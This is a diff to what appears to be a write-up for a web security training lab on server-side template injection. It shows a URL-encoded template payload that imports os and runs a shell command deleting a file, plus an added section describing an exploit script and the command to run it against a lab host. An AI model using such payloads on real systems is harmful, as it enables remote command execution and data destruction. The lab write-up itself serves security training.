@@ -27,3 +27,11 @@ Use the following lab-specific payload in the indicated parameter or template:
 ```text
 blog-post-author-display=user.name}}{%25+import+os+%}{{os.system('rm%20/home/carlos/morale.txt')}
 ```
+
+## 4. Python script
+
+`exploit.py` submits the lab-specific payload. It was not executed during repository maintenance.
+
+```bash
+python3 exploit.py --host https://YOUR-LAB-ID.web-security-academy.net --cookie YOUR_SESSION_COOKIE
+```
